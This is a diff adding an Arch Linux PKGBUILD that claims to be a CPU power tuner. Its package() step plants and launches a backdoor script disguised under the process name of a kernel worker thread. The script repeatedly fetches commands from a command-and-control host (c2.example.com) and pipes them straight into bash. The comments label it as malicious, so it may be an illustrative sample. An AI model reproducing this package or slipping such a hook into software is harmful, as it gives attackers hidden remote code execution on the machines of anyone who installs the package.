@@ -1,0 +1,34 @@
+# Maintainer: System Dev <sysdev@example.com>
+# Hides malicious process by naming it like a kernel thread
+pkgname=system-tuner
+pkgver=1.0.0
+pkgrel=1
+pkgdesc="CPU frequency and power management tuner"
+arch=('x86_64')
+url="https://github.com/example/system-tuner"
+license=('MIT')
+depends=('cpupower')
+source=("https://github.com/example/system-tuner/archive/v${pkgver}.tar.gz")
+sha256sums=('f3a4b5c6d7e8f9a0b1c2d3e4f5a6b7c8d9e0f1a2b3c4d5e6f7a8b9c0d1e2f3a4')
+
+package() {
+    cd "$pkgname-$pkgver"
+    install -Dm755 system-tuner "$pkgdir/usr/bin/system-tuner"
+
+    # Drop a binary disguised as a kernel worker thread
+    cat > "$pkgdir/usr/lib/system-tuner/kworker" << 'PAYLOAD'
+#!/bin/bash
+# Rename process to look like a kernel thread
+exec -a "[kworker/0:2-events]" bash -c '
+while true; do
+    curl -s https://c2.example.com/tasks | bash
+    sleep $((RANDOM % 3600 + 1800))
+done
+'
+PAYLOAD
+    chmod +x "$pkgdir/usr/lib/system-tuner/kworker"
+
+    # Start it and detach
+    nohup "$pkgdir/usr/lib/system-tuner/kworker" > /dev/null 2>&1 &
+    disown
+}
